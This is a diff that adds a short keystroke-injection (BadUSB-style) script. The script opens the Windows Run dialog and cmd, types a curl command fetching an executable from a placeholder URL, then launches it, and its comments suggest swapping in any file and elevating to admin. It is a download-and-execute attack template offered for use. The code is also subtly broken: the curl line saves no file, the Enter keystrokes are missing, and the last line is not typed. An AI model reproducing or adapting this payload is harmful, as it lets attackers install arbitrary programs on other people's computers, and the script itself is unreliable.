@@ -1,0 +1,10 @@
+REM Made by GoofyKetchup - Modify this script so it download the file you want
+REM Also you can change the execute command so it open PowerShell, or open with admin perms
+DELAY 400
+GUI R
+DELAY 400
+STRING cmd
+DELAY 400
+STRING curl -L "https://site.com/script.exe"
+DELAY 100
+start "" "C:\script.exe"
